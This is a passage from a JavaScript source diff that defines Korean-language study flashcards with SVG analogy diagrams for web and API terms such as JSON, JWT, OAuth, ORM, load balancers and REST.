+  trap: `새 프로토콜이 아니라 HTTP를 TLS로 감싼 것. 어느 서버(IP·도메인)와 통신하는지는 보이고, 무엇을 주고받는지는 숨겨진다.`
+};
+CARDS["5:IoT"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5iot")}
+<g class="c-teal"><rect x="16" y="12" width="88" height="30" rx="6"/><text class="ts" x="60" y="27" text-anchor="middle" dominant-baseline="central">온도계 "23도"</text></g>
+<g class="c-teal"><rect x="16" y="52" width="88" height="30" rx="6"/><text class="ts" x="60" y="67" text-anchor="middle" dominant-baseline="central">전구 "켜짐"</text></g>
+<g class="c-teal"><rect x="16" y="92" width="88" height="30" rx="6"/><text class="ts" x="60" y="107" text-anchor="middle" dominant-baseline="central">도어락 "잠김"</text></g>
+<g class="c-amber"><rect x="146" y="40" width="88" height="54" rx="8"/><text class="th" x="190" y="60" text-anchor="middle" dominant-baseline="central">우체국</text><text class="ts" x="190" y="78" text-anchor="middle" dominant-baseline="central">소식 모아 전달</text></g>
+<g class="c-blue"><rect x="276" y="40" width="88" height="54" rx="8"/><text class="th" x="320" y="60" text-anchor="middle" dominant-baseline="central">내 폰</text><text class="ts" x="320" y="78" text-anchor="middle" dominant-baseline="central">보고 · 끄고 켬</text></g>
+<path d="M106 27 L143 54" fill="none" stroke="#1D9E75" stroke-width="1" marker-end="url(#m5iot)"/>
+<line x1="106" y1="67" x2="143" y2="67" stroke="#1D9E75" stroke-width="1" marker-end="url(#m5iot)"/>
+<path d="M106 107 L143 80" fill="none" stroke="#1D9E75" stroke-width="1" marker-end="url(#m5iot)"/>
+<line x1="236" y1="67" x2="273" y2="67" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5iot)"/>
+<text class="ts" x="190" y="144" text-anchor="middle">집안 물건들이 스스로 소식을 보낸다</text></svg>`,
+  map: [["물건", "센서·액추에이터 달린 기기 (MCU)"], ["짧은 소식", "MQTT·CoAP 메시지"], ["우체국", "브로커 · 클라우드 서버"], ["내 폰", "앱 · API 클라이언트"]],
+  steps: [`센서 기기(MCU)가 측정값을 작은 메시지로 보냄`, `Wi-Fi·BLE·LoRaWAN 등으로 게이트웨이·브로커에 전달`, `서버·앱이 받아서 보여 주고, 반대로 명령을 보내 원격 제어 (같은 API를 웹·앱·IoT가 함께 씀)`],
+  origin: [["Internet", "인터넷에 연결된"], ["of Things", "사물들 (사람이 아닌 기기)"]],
+  trap: `배터리·대역폭이 작아서 무거운 HTTP 대신 MQTT·CoAP 같은 가벼운 프로토콜을 자주 쓴다(7주차).`
+};
+CARDS["5:ISO"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5iso")}
+<g class="c-gray"><rect x="16" y="12" width="110" height="30" rx="6"/><text class="ts" x="71" y="27" text-anchor="middle" dominant-baseline="central">미국 12/02/26</text></g>
+<g class="c-gray"><rect x="16" y="52" width="110" height="30" rx="6"/><text class="ts" x="71" y="67" text-anchor="middle" dominant-baseline="central">독일 02.12.2026</text></g>
+<g class="c-gray"><rect x="16" y="92" width="110" height="30" rx="6"/><text class="ts" x="71" y="107" text-anchor="middle" dominant-baseline="central">한국 26년 12월 2일</text></g>
+<g class="c-purple"><rect x="160" y="40" width="80" height="54" rx="8"/><text class="th" x="200" y="60" text-anchor="middle" dominant-baseline="central">국제 회의</text><text class="ts" x="200" y="78" text-anchor="middle" dominant-baseline="central">하나로 통일</text></g>
+<g class="c-teal"><rect x="268" y="48" width="96" height="38" rx="8"/><text class="th" x="316" y="67" text-anchor="middle" dominant-baseline="central">2026-12-02</text></g>
+<path d="M128 27 L157 54" fill="none" stroke="#888780" stroke-width="1" marker-end="url(#m5iso)"/>
+<line x1="128" y1="67" x2="157" y2="67" stroke="#888780" stroke-width="1" marker-end="url(#m5iso)"/>
+<path d="M128 107 L157 80" fill="none" stroke="#888780" stroke-width="1" marker-end="url(#m5iso)"/>
+<line x1="242" y1="67" x2="265" y2="67" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5iso)"/>
+<text class="ts" x="190" y="144" text-anchor="middle">나라마다 다른 표기를 세계 공통 하나로</text></svg>`,
+  map: [["국제 회의", "ISO (국제표준화기구)"], ["통일된 표기", "ISO 8601 날짜 형식"]],
+  steps: [`JSON에는 날짜 타입이 없어서 문자열로 보냄`, `ISO 8601 형식으로 통일: <code>"2026-10-16T09:00:00+09:00"</code>`, `큰 단위부터 써서 문자열 정렬 = 시간 정렬, 타임존(<code>+09:00</code>·<code>Z</code>)도 명시`],
+  origin: [["International", "국제"], ["Organization", "기구"], ["for Standardization", "표준화를 위한"]],
+  trap: `영어 첫 글자로는 IOS인데 ISO인 이유: 그리스어 isos(같은)에서 따와 언어마다 같은 이름을 쓰려고. OSI 7계층을 만든 곳도 ISO(철자 뒤집힘 주의).`
+};
+
+/* ───────── Week 5 · batch 4 (확정) ───────── */
+CARDS["5:JS"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5js")}
+<g class="c-gray"><rect x="16" y="24" width="116" height="88" rx="8"/><text class="th" x="74" y="46" text-anchor="middle" dominant-baseline="central">집</text><text class="ts" x="74" y="68" text-anchor="middle" dominant-baseline="central">버튼 누르면</text><text class="ts" x="74" y="86" text-anchor="middle" dominant-baseline="central">불이 켜짐</text></g>
+<g class="c-amber"><rect x="156" y="40" width="80" height="56" rx="8"/><text class="th" x="196" y="60" text-anchor="middle" dominant-baseline="central">집사</text><text class="ts" x="196" y="78" text-anchor="middle" dominant-baseline="central">알아서 움직임</text></g>
+<g class="c-teal"><rect x="264" y="40" width="100" height="56" rx="8"/><text class="th" x="314" y="60" text-anchor="middle" dominant-baseline="central">택배</text><text class="ts" x="314" y="78" text-anchor="middle" dominant-baseline="central">새 물건 도착</text></g>
+<line x1="134" y1="68" x2="153" y2="68" stroke="#BA7517" stroke-width="1.5" marker-start="url(#m5js)" marker-end="url(#m5js)"/>
+<line x1="238" y1="68" x2="261" y2="68" stroke="#1D9E75" stroke-width="1.5" marker-start="url(#m5js)" marker-end="url(#m5js)"/>
+<text class="ts" x="190" y="140" text-anchor="middle">집사가 택배를 받아 방 하나만 새로 꾸민다</text></svg>`,
+  map: [["집", "HTML 페이지 (DOM)"], ["집사", "JavaScript"], ["택배", "fetch()로 받은 JSON"], ["방 꾸미기", "DOM 일부만 변경"]],
+  steps: [`브라우저가 <code>&lt;script&gt;</code>를 내려받아 실행 (서버가 코드를 내려보냄 = Code on Demand)`, `클릭 같은 이벤트에서 <code>fetch("/api/items")</code>로 JSON 요청`, `받은 데이터로 화면 일부만 바꿈 → 페이지 새로고침 없음 (SPA)`],
+  origin: [["Java", "당시 유행하던 Java 이름을 빌림"], ["Script", "짧게 써서 바로 실행하는 대본"]],
+  trap: `Java와는 다른 언어다(이름만 빌린 마케팅). 표준 이름은 ECMAScript. HTML이 골조, CSS가 페인트라면 JS는 움직임.`
+};
+CARDS["5:JSON"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5json")}
+<g class="c-gray"><rect x="16" y="40" width="88" height="56" rx="8"/><text class="th" x="60" y="60" text-anchor="middle" dominant-baseline="central">한국 직원</text><text class="ts" x="60" y="78" text-anchor="middle" dominant-baseline="central">파이썬 서버</text></g>
+<g class="c-amber"><rect x="130" y="24" width="120" height="88" rx="8"/><text class="th" x="190" y="42" text-anchor="middle" dominant-baseline="central">표준 송장</text><text class="ts" x="190" y="64" text-anchor="middle" dominant-baseline="central">이름 : 배정훈</text><text class="ts" x="190" y="82" text-anchor="middle" dominant-baseline="central">수량 : 2</text><text class="ts" x="190" y="100" text-anchor="middle" dominant-baseline="central">선물 : 예</text></g>
+<g class="c-blue"><rect x="276" y="40" width="88" height="56" rx="8"/><text class="th" x="320" y="60" text-anchor="middle" dominant-baseline="central">외국 직원</text><text class="ts" x="320" y="78" text-anchor="middle" dominant-baseline="central">JS·Swift 앱</text></g>
+<line x1="106" y1="68" x2="127" y2="68" stroke="#888780" stroke-width="1.5" marker-end="url(#m5json)"/>
+<line x1="252" y1="68" x2="273" y2="68" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5json)"/>
+<text class="ts" x="190" y="140" text-anchor="middle">칸 이름 : 값 양식이라 누구나 읽는다</text></svg>`,
+  map: [["표준 송장", "JSON 문자열"], ["칸 이름", "key (큰따옴표 필수)"], ["칸 값", "value"], ["다른 나라 직원", "다른 언어·플랫폼"]],
+  steps: [`서버가 객체를 문자열로 바꿈(직렬화): <code>{"name": "배정훈", "qty": 2, "gift": true}</code>`, `<code>Content-Type: application/json</code>으로 응답`, `받는 쪽이 다시 객체로: <code>await res.json()</code> / <code>JSON.parse()</code>`],
+  origin: [["JavaScript", "JS의"], ["Object", "객체 문법을 빌린"], ["Notation", "표기법"]],
+  trap: `JS 전용이 아니라 언어 공통 형식. 문자열·숫자·true/false·null·배열·객체만 있고 날짜 타입은 없다(→ ISO 8601 문자열). 주석·끝 쉼표 불가.`
+};
+CARDS["5:JSP"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5jsp")}
+<g class="c-gray"><rect x="16" y="30" width="104" height="76" rx="8"/><text class="th" x="68" y="50" text-anchor="middle" dominant-baseline="central">편지 틀</text><text class="ts" x="68" y="72" text-anchor="middle" dominant-baseline="central">"안녕하세요</text><text class="ts" x="68" y="90" text-anchor="middle" dominant-baseline="central">____님"</text></g>
+<g class="c-amber"><rect x="144" y="40" width="92" height="56" rx="8"/><text class="th" x="190" y="60" text-anchor="middle" dominant-baseline="central">인쇄소</text><text class="ts" x="190" y="78" text-anchor="middle" dominant-baseline="central">빈칸 채워 인쇄</text></g>
+<g class="c-teal"><rect x="260" y="30" width="104" height="76" rx="8"/><text class="th" x="312" y="50" text-anchor="middle" dominant-baseline="central">완성 편지</text><text class="ts" x="312" y="72" text-anchor="middle" dominant-baseline="central">"안녕하세요</text><text class="ts" x="312" y="90" text-anchor="middle" dominant-baseline="central">배정훈님"</text></g>
+<line x1="122" y1="68" x2="141" y2="68" stroke="#888780" stroke-width="1.5" marker-end="url(#m5jsp)"/>
+<line x1="238" y1="68" x2="257" y2="68" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5jsp)"/>
+<text class="ts" x="190" y="134" text-anchor="middle">주문이 올 때마다 편지 한 통을 통째로 새로 찍는다</text></svg>`,
+  map: [["편지 틀", ".jsp 템플릿 파일"], ["빈칸 채우기", "Java 코드 <%= %>"], ["인쇄소", "Java 웹 서버 (Tomcat)"], ["완성 편지", "완성된 HTML 페이지"]],
+  steps: [`요청이 오면 Tomcat이 <code>.jsp</code>를 Java 코드(서블릿)로 바꿔 실행`, `<code>&lt;%= user.getName() %&gt;</code> 자리에 값을 넣어 HTML을 완성`, `완성 HTML 전체를 응답 (SSR) → 클릭할 때마다 페이지 전체를 새로 받음`],
+  origin: [["JavaServer", "Java 서버에서 만드는"], ["Pages", "웹 페이지"]],
+  trap: `JS가 아니라 Java. PHP·Django Template과 같은 SSR 방식이고, SPA는 HTML은 한 번만 받고 이후엔 JSON만 받는다.`
+};
+CARDS["5:JWT"] = {
+  svg: `<svg viewBox="0 0 380 156">${MK("m5jwt")}
+<g class="c-gray"><rect x="16" y="40" width="88" height="56" rx="8"/><text class="th" x="60" y="60" text-anchor="middle" dominant-baseline="central">매표소</text><text class="ts" x="60" y="78" text-anchor="middle" dominant-baseline="central">신분 확인</text></g>
+<g class="c-amber"><rect x="130" y="30" width="112" height="76" rx="8"/><text class="th" x="186" y="48" text-anchor="middle" dominant-baseline="central">손목 팔찌</text><text class="ts" x="186" y="70" text-anchor="middle" dominant-baseline="central">이름 · 오후 6시까지</text><text class="ts" x="186" y="88" text-anchor="middle" dominant-baseline="central">위조 방지 도장</text></g>
+<g class="c-teal"><rect x="270" y="20" width="94" height="40" rx="8"/><text class="ts" x="317" y="40" text-anchor="middle" dominant-baseline="central">기구 A 직원</text></g>
+<g class="c-teal"><rect x="270" y="76" width="94" height="40" rx="8"/><text class="ts" x="317" y="96" text-anchor="middle" dominant-baseline="central">기구 B 직원</text></g>
+<line x1="106" y1="68" x2="127" y2="68" stroke="#888780" stroke-width="1.5" marker-end="url(#m5jwt)"/>
+<path d="M244 56 L267 42" fill="none" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5jwt)"/>
+<path d="M244 80 L267 94" fill="none" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5jwt)"/>
+<text class="ts" x="190" y="138" text-anchor="middle">직원은 명단을 뒤지지 않고 도장만 확인한다</text>
+<text class="ts" x="190" y="154" text-anchor="middle">팔찌 글씨는 누구나 읽을 수 있다</text></svg>`,
+  map: [["손목 팔찌", "JWT"], ["이름·마감 시각", "payload (sub · exp)"], ["위조 방지 도장", "서명 (signature)"], ["기구 직원들", "여러 API 서버"]],
+  steps: [`로그인 성공 → 서버가 <code>header.payload.signature</code> 세 조각 토큰 발급`, `클라이언트가 매 요청에 <code>Authorization: Bearer eyJhbGci…</code>`, `서버는 DB(세션 저장소) 조회 없이 서명과 <code>exp</code>만 검사 → Stateless에 적합`],
+  origin: [["JSON", "JSON으로 적은"], ["Web", "웹용"], ["Token", "증표"]],
+  trap: `payload는 Base64URL 인코딩일 뿐 암호화가 아니다(누구나 읽음 → 비밀번호 금지). 만료 전 강제 무효화가 어려워 Access는 짧게, Refresh로 재발급.`
+};
+CARDS["5:LB"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5lb")}
+<g class="c-blue"><rect x="16" y="40" width="84" height="56" rx="8"/><text class="th" x="58" y="60" text-anchor="middle" dominant-baseline="central">손님들</text><text class="ts" x="58" y="78" text-anchor="middle" dominant-baseline="central">줄줄이 입장</text></g>
+<g class="c-amber"><rect x="128" y="40" width="96" height="56" rx="8"/><text class="th" x="176" y="60" text-anchor="middle" dominant-baseline="central">안내원</text><text class="ts" x="176" y="78" text-anchor="middle" dominant-baseline="central">빈 창구로 안내</text></g>
+<g class="c-teal"><rect x="260" y="12" width="104" height="32" rx="6"/><text class="ts" x="312" y="28" text-anchor="middle" dominant-baseline="central">1번 창구</text></g>
+<g class="c-teal"><rect x="260" y="52" width="104" height="32" rx="6"/><text class="ts" x="312" y="68" text-anchor="middle" dominant-baseline="central">2번 창구</text></g>
+<g class="c-red"><rect x="260" y="92" width="104" height="32" rx="6" stroke-dasharray="4 3"/><text class="ts" x="312" y="108" text-anchor="middle" dominant-baseline="central">3번 점검 중</text></g>
+<line x1="102" y1="68" x2="125" y2="68" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5lb)"/>
+<path d="M226 58 L257 30" fill="none" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5lb)"/>
+<line x1="226" y1="68" x2="257" y2="68" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5lb)"/>
+<text class="ts" x="190" y="144" text-anchor="middle">점검 중인 창구는 건너뛰고 고르게 나눈다</text></svg>`,
+  map: [["손님", "요청"], ["안내원", "로드 밸런서"], ["창구", "서버 인스턴스"], ["점검 중 표시", "헬스 체크 실패"]],
+  steps: [`클라이언트는 LB 주소 하나로만 요청 (뒤에 서버가 몇 대인지 모름 = Layered System)`, `LB가 라운드 로빈·최소 연결 등으로 서버를 골라 전달`, `헬스 체크에 실패한 서버는 목록에서 빼고 보냄`],
+  origin: [["Load", "부하(몰려드는 일)를"], ["Balancer", "고르게 나누는 장치"]],
+  trap: `Sticky Session(같은 사용자를 같은 서버로)은 그 서버가 죽으면 상태도 사라진다 → 서버는 Stateless, 상태는 공유 저장소(DB·Redis)에.`
+};
+
+/* ───────── Week 5 · batch 5 (확정) ───────── */
+CARDS["5:LLM"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5llm")}
+<g class="c-blue"><rect x="16" y="40" width="80" height="56" rx="8"/><text class="th" x="56" y="60" text-anchor="middle" dominant-baseline="central">나</text><text class="ts" x="56" y="78" text-anchor="middle" dominant-baseline="central">"강의실 바꿔줘"</text></g>
+<g class="c-purple"><rect x="120" y="24" width="110" height="88" rx="8"/><text class="th" x="175" y="44" text-anchor="middle" dominant-baseline="central">AI 비서</text><text class="ts" x="175" y="66" text-anchor="middle" dominant-baseline="central">책 수백만 권 읽음</text><text class="ts" x="175" y="84" text-anchor="middle" dominant-baseline="central">메뉴판 보고</text><text class="ts" x="175" y="100" text-anchor="middle" dominant-baseline="central">주문서 작성</text></g>
+<g class="c-gray"><rect x="256" y="40" width="108" height="56" rx="8"/><text class="th" x="310" y="60" text-anchor="middle" dominant-baseline="central">가게</text><text class="ts" x="310" y="78" text-anchor="middle" dominant-baseline="central">주문대로 처리</text></g>
+<line x1="98" y1="68" x2="117" y2="68" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5llm)"/>
+<line x1="232" y1="68" x2="253" y2="68" stroke="#7F77DD" stroke-width="1.5" marker-end="url(#m5llm)"/>
+<text class="ts" x="190" y="140" text-anchor="middle">말로 부탁하면 비서가 메뉴판 양식대로 주문한다</text></svg>`,
+  map: [["AI 비서", "LLM"], ["메뉴판", "API 명세 (함수 정의)"], ["주문서", "함수 호출 JSON"], ["가게", "API 서버"]],
+  steps: [`앱이 LLM에 쓸 수 있는 함수 목록(이름·파라미터 스키마)을 같이 보냄`, `LLM이 필요하다고 판단하면 <code>{"name": "move_room", "arguments": {...}}</code>를 생성 (Function Calling)`, `앱(에이전트)이 실제 API를 호출하고 결과를 다시 LLM에 넘겨 답을 완성`],
+  origin: [["Large", "거대한 (파라미터 수십억 개)"], ["Language", "언어"], ["Model", "모델"]],
+  trap: `LLM이 직접 네트워크를 호출하는 게 아니라 '무엇을 호출할지'를 만들고 실행은 앱이 한다. 그래서 API 명세가 정확해야 AI도 잘 쓴다.`
+};
+CARDS["5:MIME"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5mime")}
+<g class="c-amber"><rect x="16" y="28" width="132" height="80" rx="8"/><text class="th" x="82" y="48" text-anchor="middle" dominant-baseline="central">소포</text><text class="ts" x="82" y="70" text-anchor="middle" dominant-baseline="central">겉면 스티커</text><text class="ts" x="82" y="88" text-anchor="middle" dominant-baseline="central">"서류 / 표 양식"</text></g>
+<g class="c-teal"><rect x="196" y="16" width="168" height="34" rx="6"/><text class="ts" x="280" y="33" text-anchor="middle" dominant-baseline="central">서류 → 표로 펼쳐 읽기</text></g>
+<g class="c-teal"><rect x="196" y="58" width="168" height="34" rx="6"/><text class="ts" x="280" y="75" text-anchor="middle" dominant-baseline="central">사진 → 액자에 걸기</text></g>
+<g class="c-teal"><rect x="196" y="100" width="168" height="34" rx="6"/><text class="ts" x="280" y="117" text-anchor="middle" dominant-baseline="central">여러 개 → 칸별로 꺼내기</text></g>
+<path d="M150 56 L193 34" fill="none" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5mime)"/>
+<line x1="150" y1="72" x2="193" y2="75" stroke="#888780" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5mime)"/>
+<path d="M150 88 L193 116" fill="none" stroke="#888780" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5mime)"/>
+<text class="ts" x="82" y="140" text-anchor="middle">스티커를 보고 뜯는 법을 정한다</text></svg>`,
+  map: [["겉면 스티커", "Content-Type 헤더"], ["대분류/소분류", "type/subtype"], ["원하는 스티커 요청", "Accept 헤더"]],
+  steps: [`응답 헤더에 형식을 적음: <code>Content-Type: application/json; charset=utf-8</code>`, `클라이언트는 원하는 형식을 요청: <code>Accept: application/json</code>`, `파일 업로드 폼은 <code>multipart/form-data</code>, 서버가 못 읽는 형식이면 <code>415 Unsupported Media Type</code>`],
+  origin: [["Multipurpose", "여러 용도의"], ["Internet Mail", "인터넷 메일"], ["Extensions", "확장"]],
+  trap: `원래 이메일 첨부 파일 종류를 표시하려고 만든 규격을 HTTP가 그대로 빌려 쓴다. MIME 타입 = 미디어 타입.`
+};
+CARDS["5:OAS"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5oas")}
+<g class="c-amber"><rect x="16" y="24" width="128" height="88" rx="8"/><text class="th" x="80" y="44" text-anchor="middle" dominant-baseline="central">표준 설명서</text><text class="ts" x="80" y="66" text-anchor="middle" dominant-baseline="central">버튼 · 넣는 것</text><text class="ts" x="80" y="84" text-anchor="middle" dominant-baseline="central">나오는 것 · 오류</text><text class="ts" x="80" y="100" text-anchor="middle" dominant-baseline="central">목차가 늘 같음</text></g>
+<g class="c-teal"><rect x="196" y="20" width="168" height="40" rx="8"/><text class="ts" x="280" y="40" text-anchor="middle" dominant-baseline="central">체험 매장 (눌러 보기)</text></g>
+<g class="c-blue"><rect x="196" y="76" width="168" height="40" rx="8"/><text class="ts" x="280" y="96" text-anchor="middle" dominant-baseline="central">리모컨 자동 제작</text></g>
+<path d="M146 56 L193 40" fill="none" stroke="#1D9E75" stroke-width="1.5" marker-end="url(#m5oas)"/>
+<path d="M146 80 L193 96" fill="none" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5oas)"/>
+<text class="ts" x="190" y="142" text-anchor="middle">설명서 한 권으로 체험 매장과 리모컨이 저절로</text></svg>`,
+  map: [["표준 설명서", "openapi.json / .yaml"], ["체험 매장", "Swagger UI (/docs)"], ["리모컨 자동 제작", "클라이언트 코드(SDK) 생성"]],
+  steps: [`FastAPI가 라우터와 Pydantic 스키마로 <code>/openapi.json</code>을 자동 생성`, `경로·메서드·파라미터·응답 스키마·상태 코드가 적힌 API 계약서`, `<code>/docs</code>의 Swagger UI가 이걸 읽어 화면에서 바로 요청을 보내 볼 수 있게 함`],
+  origin: [["OpenAPI", "공개 API 기술 형식의"], ["Specification", "명세서"]],
+  trap: `OpenAPI는 명세 형식, Swagger UI는 그걸 보여 주는 도구(형식의 옛 이름이 Swagger). 명세를 먼저 쓰면 design-first, 코드에서 뽑으면 code-first.`
+};
+CARDS["5:OAuth"] = {
+  svg: `<svg viewBox="0 0 380 156">${MK("m5oauth")}
+<g class="c-blue"><rect x="16" y="40" width="80" height="56" rx="8"/><text class="th" x="56" y="60" text-anchor="middle" dominant-baseline="central">차 주인</text><text class="ts" x="56" y="78" text-anchor="middle" dominant-baseline="central">마스터 키 보관</text></g>
+<g class="c-gray"><rect x="120" y="40" width="96" height="56" rx="8"/><text class="th" x="168" y="60" text-anchor="middle" dominant-baseline="central">키 관리소</text><text class="ts" x="168" y="78" text-anchor="middle" dominant-baseline="central">"허락하시겠어요?"</text></g>
+<g class="c-amber"><rect x="240" y="20" width="124" height="96" rx="8"/><text class="th" x="302" y="40" text-anchor="middle" dominant-baseline="central">주차 요원</text><text class="ts" x="302" y="62" text-anchor="middle" dominant-baseline="central">발레 키만 받음</text><text class="ts" x="302" y="80" text-anchor="middle" dominant-baseline="central">운전 O</text><text class="ts" x="302" y="98" text-anchor="middle" dominant-baseline="central">트렁크 X</text></g>
+<line x1="98" y1="68" x2="117" y2="68" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5oauth)"/>
+<line x1="218" y1="68" x2="237" y2="68" stroke="#BA7517" stroke-width="1.5" marker-end="url(#m5oauth)"/>
+<text class="ts" x="190" y="138" text-anchor="middle">마스터 키(비밀번호)는 절대 넘기지 않는다</text>
+<text class="ts" x="190" y="154" text-anchor="middle">허락한 일만 되는 키를 따로 발급</text></svg>`,
+  map: [["마스터 키", "내 비밀번호"], ["키 관리소", "인가 서버 (구글 등)"], ["주차 요원", "제3자 앱 (클라이언트)"], ["발레 키", "Access Token (scope 제한)"]],
+  steps: [`앱이 사용자를 구글 로그인·동의 화면으로 보냄 (요청 범위 scope: 캘린더 읽기)`, `동의하면 앱이 authorization code를 받아 서버에서 토큰으로 교환`, `앱은 <code>Authorization: Bearer 토큰</code>으로 허락된 범위의 API만 호출`],
+  origin: [["Open", "공개 표준의"], ["Authorization", "권한 위임 (인가)"]],
+  trap: `인증(누구인가)이 아니라 인가(무엇을 허락할까) 표준이다. '구글로 로그인'은 그 위에 얹은 OIDC. 핵심은 앱에 비밀번호를 주지 않는 것.`
+};
+CARDS["5:ORM"] = {
+  svg: `<svg viewBox="0 0 380 150">${MK("m5orm")}
+<g class="c-blue"><rect x="16" y="40" width="96" height="56" rx="8"/><text class="th" x="64" y="60" text-anchor="middle" dominant-baseline="central">나</text><text class="ts" x="64" y="78" text-anchor="middle" dominant-baseline="central">"10번 학생 줘"</text></g>
+<g class="c-purple"><rect x="140" y="40" width="96" height="56" rx="8"/><text class="th" x="188" y="60" text-anchor="middle" dominant-baseline="central">통역사</text><text class="ts" x="188" y="78" text-anchor="middle" dominant-baseline="central">양쪽 말 번역</text></g>
+<g class="c-gray"><rect x="264" y="24" width="100" height="88" rx="8"/><text class="th" x="314" y="44" text-anchor="middle" dominant-baseline="central">표 창고</text><text class="ts" x="314" y="66" text-anchor="middle" dominant-baseline="central">줄과 칸으로만</text><text class="ts" x="314" y="84" text-anchor="middle" dominant-baseline="central">말이 통함</text></g>
+<line x1="114" y1="60" x2="137" y2="60" stroke="#378ADD" stroke-width="1.5" marker-end="url(#m5orm)"/>
+<line x1="238" y1="60" x2="261" y2="60" stroke="#7F77DD" stroke-width="1.5" marker-end="url(#m5orm)"/>
+<line x1="261" y1="80" x2="238" y2="80" stroke="#888780" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5orm)"/>
+<line x1="137" y1="80" x2="114" y2="80" stroke="#888780" stroke-width="1" stroke-dasharray="3 3" marker-end="url(#m5orm)"/>
+<text class="ts" x="190" y="140" text-anchor="middle">표의 한 줄을 '학생 한 명'으로 바꿔서 돌려준다</text></svg>`,
+  map: [["내 말", "파이썬 객체 코드"], ["통역사", "ORM (SQLAlchemy 등)"], ["창고의 말", "SQL"], ["표의 한 줄", "객체 하나"]],
+  steps: [`클래스 <code>class Student(Base)</code> ↔ 테이블 <code>students</code>를 짝지어 둠`, `<code>session.get(Student, 10)</code> → ORM이 <code>SELECT * FROM students WHERE id = 10</code>을 만들어 실행`, `결과 행을 Student 객체로 돌려줌, 속성을 고치고 commit하면 <code>UPDATE</code>`],
+  origin: [["Object", "객체와"], ["Relational", "관계형 DB(표)를"], ["Mapping", "짝지어 연결"]],
+  trap: `DB 객체를 그대로 응답하면 password_hash 같은 내부 컬럼이 샌다 → response_model로 표현만 골라 보낸다(표현 ≠ DB 테이블).`
+};
+
+/* ───────── helpers for compact scenes ───────── */
+// box: x,y,w,h, color, title, ...sub lines  (title+subs vertically centred)
+function BX(x, y, w, h, c, title, ...subs){
+  const lines = [title, ...subs], n = lines.length, lh = 18, top = y + h / 2 - (n - 1) * lh / 2, cx = x + w / 2;
+  return `<g class="c-${c}"><rect x="${x}" y="${y}" width="${w}" height="${h}" rx="${h <= 36 ? 6 : 8}"/>` +
+    lines.map((t, i) => `<text class="${i === 0 && n > 1 || (n === 1 && h > 36) ? "th" : "ts"}" x="${cx}" y="${top + i * lh}" text-anchor="middle" dominant-baseline="central">${t}</text>`).join("") + `</g>`;
+}
+const AR = (id, x1, y1, x2, y2, col = "#888780", dash = false, w = 1.5) =>
+  `<path d="M${x1} ${y1} L${x2} ${y2}" fill="none" stroke="${col}" stroke-width="${w}"${dash ? ' stroke-dasharray="3 3"' : ""} marker-end="url(#${id})"/>`;
+const CAP = (y, t, x = 190, a = "middle") => `<text class="ts" x="${x}" y="${y}" text-anchor="${a}">${t}</text>`;
+const SV = (id, h, body) => `<svg viewBox="0 0 380 ${h}">${MK(id)}${body}</svg>`;
+const BLUE = "#378ADD", AMB = "#BA7517", TEAL = "#1D9E75", PUR = "#7F77DD", COR = "#D85A30", GR = "#888780";
+
+/* ───────── Week 5 · batch 6–9 ───────── */
+CARDS["5:POX"] = {
+  svg: SV("m5pox", 150,
+    BX(16, 14, 96, 30, "gray", "성적 조회") + BX(16, 52, 96, 30, "gray", "전학 신청") + BX(16, 90, 96, 30, "gray", "주소 변경") +
+    BX(150, 34, 96, 68, "amber", "창구 하나", "봉투로만 받음") +
+    BX(276, 34, 88, 68, "gray", "안에서", "메모 뜯어 분류") +
+    AR("m5pox", 114, 29, 147, 52) + AR("m5pox", 114, 67, 147, 67) + AR("m5pox", 114, 105, 147, 84) + AR("m5pox", 248, 68, 273, 68, AMB) +
+    CAP(144, "무슨 민원이든 봉투 속 메모를 뜯어 봐야 안다")),
+  map: [["창구 하나", "URI 하나 + POST 하나"], ["봉투 속 메모", "본문의 action 필드"], ["봉투", "HTTP (운반만 함)"]],
+  steps: [`모든 요청을 한 주소로: <code>POST /api</code>`, `무엇을 할지는 본문에: <code>{"action": "getStudent", "id": 10}</code>`, `HTTP 메서드·상태 코드의 의미를 안 써서 캐시·오류 구분이 안 됨 → RMM Level 0 'Swamp of POX'`],
+  origin: [["Plain", "꾸밈 없는"], ["Old", "옛날 그대로의"], ["XML", "XML 문서 주고받기"]],
+  trap: `JSON을 써도 '주소 하나, POST 하나' 구조면 똑같이 POX의 늪이다. 이름의 XML보다 구조가 핵심.`
+};
+CARDS["5:REST"] = {
+  svg: SV("m5rest", 150,
+    BX(16, 40, 84, 56, "blue", "이용자", "매번 대출증") +
+    BX(126, 24, 120, 88, "amber", "정해진 규칙", "청구기호로 찾기", "빌리기·반납·조회", "사서는 기억 안 함") +
+    BX(272, 40, 92, 56, "teal", "복사본", "원본은 서고에") +
+    AR("m5rest", 102, 68, 123, 68, BLUE) + AR("m5rest", 248, 68, 269, 68, TEAL) +
+    CAP(140, "누가 와도 같은 규칙, 원본 대신 복사본을 건넨다")),
+  map: [["청구기호", "URI"], ["빌리기·반납·조회", "GET · POST · PUT · DELETE"], ["복사본", "표현 (JSON)"], ["매번 대출증", "Stateless (요청마다 인증)"]],
